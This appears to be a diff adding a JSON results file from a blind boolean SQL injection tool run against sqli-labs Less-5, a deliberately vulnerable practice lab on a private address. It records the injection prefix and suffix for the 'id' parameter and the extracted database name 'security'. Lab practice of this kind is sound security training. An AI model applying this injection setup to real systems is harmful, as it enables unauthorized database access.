@@ -1,0 +1,20 @@
+{
+  "target": {
+    "url": "http://192.168.159.129/sqli-labs/Less-5/",
+    "method": "GET",
+    "param": "id",
+    "prefix": "1' and ",
+    "suffix": "-- ",
+    "true_mark": "You are in"
+  },
+  "started_at": "2026-12-23T16:39:20",
+  "elapsed_sec": 0.24,
+  "requests": 64,
+  "results": [
+    {
+      "expr": "database()",
+      "length": 8,
+      "value": "security"
+    }
+  ]
+}
